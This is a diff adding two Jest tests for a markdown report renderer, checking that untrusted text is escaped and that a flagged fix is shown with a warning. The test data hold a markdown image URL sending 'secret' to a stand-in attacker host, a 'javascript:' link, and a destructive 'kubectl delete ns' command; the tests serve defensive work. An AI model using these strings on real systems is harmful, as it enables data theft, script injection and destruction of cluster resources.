@@ -108,6 +108,31 @@ describe("markdown report (FR-8)", () => {
     expect(out).toContain("- a | b c (`ev:event:1`)");
   });
 
+  it("escapes link and image syntax in untrusted text so nothing is fetched or clickable", () => {
+    const out = renderMarkdown(
+      report({
+        finding: {
+          ...report().finding!,
+          summary: "see ![x](https://attacker.invalid/?d=secret) and [docs](javascript:alert(1))",
+          claims: [{ text: "[click](https://attacker.invalid)", evidenceIds: ["ev:event:1"] }],
+        },
+      }),
+    );
+    expect(out).not.toMatch(/!\[x\]\(/);
+    expect(out).not.toMatch(/(?<!\\)\[docs\]\(/);
+    expect(out).toContain("!\\[x\\](https://attacker.invalid/?d=secret)");
+    expect(out).toContain("- \\[click\\](https://attacker.invalid) (`ev:event:1`)");
+  });
+
+  it("shows the verifier's warning and does not present a flagged fix as a shell command", () => {
+    const out = renderMarkdown(
+      report({ finding: { ...report().finding!, suggestedFix: "kubectl -n x delete ns x", fixWarning: "uses `kubectl delete`, which deletes or disrupts resources or runs code in the cluster" } }),
+    );
+    expect(out).toContain("> **Warning:** this suggested fix uses `kubectl delete`");
+    expect(out).toContain("```text\nkubectl -n x delete ns x\n```");
+    expect(out).not.toContain("```sh\nkubectl -n x delete");
+  });
+
   it("states when no root cause was found", () => {
     const out = renderMarkdown(report({ finding: null, alternatives: [], flags: ["ambiguous"] }));
     expect(out).toContain("## Root cause: not determined");
